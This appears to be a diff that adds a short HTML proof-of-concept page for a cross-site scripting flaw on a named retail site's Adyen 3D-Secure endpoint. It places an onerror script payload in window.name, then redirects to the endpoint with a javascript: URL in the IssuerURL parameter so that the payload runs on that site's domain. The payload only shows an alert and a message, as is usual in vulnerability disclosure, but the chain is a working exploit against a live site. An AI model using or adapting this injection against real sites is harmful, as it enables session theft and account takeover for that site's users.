@@ -1,0 +1,9 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+window.name = `<img src=x onerror="document.body.textContent='XSS on '+document.domain;alert('XSS on '+document.domain)">`;
+location.href = "https://www.theory.com/on/demandware.store/Sites-theory2_US-Site/en_US/Adyen-Adyen3D?IssuerURL=javascript:top.name&MD=x";
+</script>
+</body>
+</html>
